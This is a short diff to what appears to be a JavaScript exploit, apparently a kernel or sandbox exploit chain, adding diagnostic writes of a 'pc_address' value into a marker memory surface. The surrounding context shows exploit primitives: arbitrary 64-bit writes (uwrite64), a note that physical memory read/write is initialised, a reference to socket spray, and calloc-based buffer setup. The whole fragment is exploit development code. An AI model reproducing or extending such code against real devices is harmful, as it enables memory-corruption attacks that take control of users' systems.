@@ -902,6 +902,9 @@
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
+    // DIAG: store pc_address at 0x3F58 (survives past socket spray)
+    uwrite64(_marker_surface + 0x3F58n, pc_address);
+    uwrite64(_marker_surface + 0x3F5Cn, pc_address & 0xFFFn); // page alignment check
   }
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
